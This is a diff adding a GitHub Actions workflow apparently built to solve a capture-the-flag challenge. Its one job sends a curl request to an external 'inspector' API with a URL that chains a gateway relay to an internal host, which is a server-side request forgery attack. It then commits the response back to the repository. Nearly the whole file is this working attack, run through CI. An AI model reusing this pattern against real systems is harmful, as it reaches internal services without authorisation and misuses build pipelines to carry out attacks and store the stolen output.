@@ -1,0 +1,27 @@
+name: ctf-solve
+on:
+  push:
+    branches:
+      - arena/111d984c-me
+permissions:
+  contents: write
+
+jobs:
+  ctf-solve:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Solve CTF
+        run: |
+          curl -s -X POST https://df9b5fc6-ec33-41dc-8252-72bf1021b152.redx.site/api/inspector/inspect \
+            -H 'Content-Type: application/json' \
+            -H 'User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36' \
+            -d '{"url":"http://gateway.blackwood13.local/relay?target=http://internal-core.blackwood13.local/"}' > ctf-solve-result.json
+          cat ctf-solve-result.json
+      - name: Commit result
+        run: |
+          git config user.name 'github-actions[bot]'
+          git config user.email '41898282+github-actions[bot]@users.noreply.github.com'
+          git add ctf-solve-result.json
+          git commit -m '[skip ci] Add CTF solve result' || exit 0
+          git push origin HEAD:arena/111d984c-me
